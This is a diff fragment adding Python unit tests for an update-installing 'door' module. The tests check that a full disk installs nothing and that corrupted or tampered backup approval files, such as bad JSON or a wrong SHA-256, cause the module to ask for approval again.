+        with patch.object(door, "write_json", full):
+            got = self.install(LATER)
+        self.assertEqual((got["ok"], got["kind"], self.sent), (False, "approved", sent), got)
+        self.assertIn("(No space left on device), so nothing was installed", got["why"])
+        self.assertEqual(self.notes(), notes)
+
+    def test_a_note_that_nobody_can_read_asks(self):
+        path = self.root + door.BACKUP_YES_FILE
+        key, said = f"{REPO}:{LIST}", f"{REPO}:{SOURCE}"
+        self.begin()
+        self.through(self.BOTH)
+        good = door.read_json(door.BACKUP_YES_FILE, {})
+        self.assertEqual(self.install(MADE)["kind"], "rule")
+        self.sent.clear()
+        for name, text in (("no JSON", '{"' + key), ("empty", ""), ("a list", "[]"), ("null", "null"),
+                           ("one entry gone", json.dumps({said: good[said]})),
+                           ("an entry that is no object", json.dumps({**good, key: good[key]["sha256"]})),
+                           ("an entry with no SHA-256", json.dumps({**good, key: {"commit": MADE}})),
+                           ("another SHA-256", json.dumps({**good, said: {**good[said], "sha256": sha(OLD)}}))):
+            with self.subTest(name):
+                with open(path, "w", encoding="utf-8") as f:
+                    f.write(text)
+                self.asks(MADE)
+        os.remove(path)
+        self.asks(MADE)
+        for text in ("[]", "{"):                    # and the next yes writes it anew
+            with open(path, "w", encoding="utf-8") as f:
+                f.write(text)
+            self.through(self.BOTH)
+            self.assertEqual(self.notes(), {path: sha(data) for path, data in self.BOTH.items()})
 
 
 def load_tests(loader, _tests, _pattern):       # test_door's own classes are its module's: only these two run here
